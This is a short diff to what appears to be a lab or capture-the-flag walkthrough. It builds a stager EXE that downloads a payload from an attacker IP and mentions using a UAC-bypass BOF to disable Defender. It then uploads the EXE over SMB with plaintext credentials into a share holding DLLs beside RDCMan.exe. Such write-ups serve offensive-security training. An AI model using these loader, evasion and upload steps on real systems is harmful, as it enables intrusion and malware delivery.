@@ -366,9 +366,30 @@ I can use `uacbypass` BOF to disable defender
 ❯❯❯ python3 gen_loader.py -u http://10.200.154.169/http.x64.bin -t exe -o updater.exe
 ```
 
-Ill then generate another staged, this time an EXE
+Ill then generate another stager, this time an EXE
 
 ```python
+❯❯❯ smbclient //sideload.hsm/IT -U 'jade.moreno'%'Winter2026'
+Try "help" to get a list of possible commands.
+smb: \> put updater.exe 
+putting file updater.exe as \updater.exe (38.7 kB/s) (average 38.7 kB/s)
+smb: \> ls
+  .                                   D        0  Thu Dec 31 23:56:45 2026
+  ..                                DHS        0  Fri Jan  9 20:05:55 2026
+  bcrypt.dll                          A   175813  Thu Dec 31 21:16:32 2026
+  DWord.dll                           A    14336  Thu Dec 31 21:57:24 2026
+  DWrite.dll                          A    14848  Thu Dec 31 22:35:56 2026
+  Eula.txt                            A     7490  Wed Jan  7 20:28:49 2026
+  notes.txt                           A       72  Mon Jan 12 01:46:30 2026
+  Penetration Test Results.pdf        A   100504  Wed Apr  1 20:14:54 2026
+  RDCMan.exe                          A 68646272  Wed Jan  7 20:28:49 2026
+  updater.exe                         A    16896  Thu Dec 31 23:56:45 2026
 
+		7731967 blocks of size 4096. 1469223 blocks available
+smb: \> 
 ```
+
+Then ill upload it to the system through SMB
+
+
 
